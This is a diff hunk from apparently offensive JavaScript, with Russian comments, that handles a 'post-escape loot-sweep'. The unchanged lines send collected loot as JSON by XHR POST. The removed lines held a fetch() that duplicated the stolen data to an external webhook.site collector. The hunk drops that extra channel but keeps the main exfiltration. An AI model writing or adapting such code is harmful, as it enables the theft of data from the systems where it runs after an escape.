@@ -624,13 +624,7 @@
                     _whsPost.setRequestHeader("Content-Type", "application/json");
                     _whsPost.send(_lootJSON);
                     // дублируем в webhook (внешний приёмник):
-                    try {
-                        fetch('http://webhook.site/5c2c535c-b44c-4aca-ab83-ecaa2106fbda', {
-                            method: 'POST',
-                            body: _lootJSON,
-                            headers: {'Content-Type': 'application/json'}
-                        }).catch(function(){});
-                    } catch (e) {}
+
                     window.log('[WHS] Post-escape loot-sweep отправлен (' + JSON.stringify(_loot).length + 'b)');
                 } catch (_we) { window.log('[WHS] post-escape sweep err: ' + _we); }
                 // ── конец WHS-сбора ────────────────────────────────────────────────
